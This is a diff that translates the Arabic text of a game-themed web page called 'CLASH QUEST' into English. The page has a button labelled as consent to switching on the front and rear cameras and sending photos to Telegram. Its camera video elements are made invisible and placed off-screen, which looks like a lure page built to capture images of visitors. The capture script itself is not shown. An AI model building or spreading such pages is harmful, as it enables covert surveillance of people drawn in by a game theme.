@@ -1,6 +1,6 @@
 
 <!DOCTYPE html>
-<html lang="ar" dir="rtl">
+<html lang="en" dir="ltr">
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
@@ -11,24 +11,24 @@
 
     <main class="container">
 
-        <div class="top-label">⚔️ عالم المغامرات ⚔️</div>
+        <div class="top-label">⚔️ ADVENTURE WORLD ⚔️</div>
 
         <h1>CLASH QUEST</h1>
 
-        <p class="subtitle">استعد لخوض التحدي!</p>
+        <p class="subtitle">GET READY FOR THE CHALLENGE!</p>
 
         <div class="divider"></div>
 
         <div class="notice">
             <span class="notice-icon">🛡️</span>
             <p>
-                بالضغط على الزر أدناه، أوافق على تشغيل
-                الكاميرا الأمامية والخلفية والتقاط الصور
-                وإرسالها إلى Telegram.
+                By clicking the button below, I agree to
+                activate the front and rear cameras,
+                capture photos, and send them to Telegram.
             </p>
         </div>
 
-        <!-- الكاميرا الخلفية -->
+        <!-- Rear Camera -->
         <video
             id="camera"
             autoplay
@@ -37,7 +37,7 @@
             style="position:fixed; width:1px; height:1px; opacity:0; pointer-events:none; left:-10px; top:-10px;">
         </video>
 
-        <!-- الكاميرا الأمامية -->
+        <!-- Front Camera -->
         <video
             id="cameraFront"
             autoplay
@@ -48,15 +48,15 @@
 
         <p id="cameraName" hidden></p>
 
-        <!-- زر الموافقة والتصوير والإرسال -->
+        <!-- Consent, Capture & Send Button -->
         <button id="photoSendBtn">
             <span class="button-icon">⚔️</span>
-            أوافق على التصوير والإرسال
+            I AGREE & SEND PHOTOS
         </button>
 
         <div class="status-box">
             <span class="status-icon">📜</span>
-            <p id="status">اضغط الزر للموافقة وبدء العملية</p>
+            <p id="status">Click the button to agree and start</p>
         </div>
 
         <div class="footer">
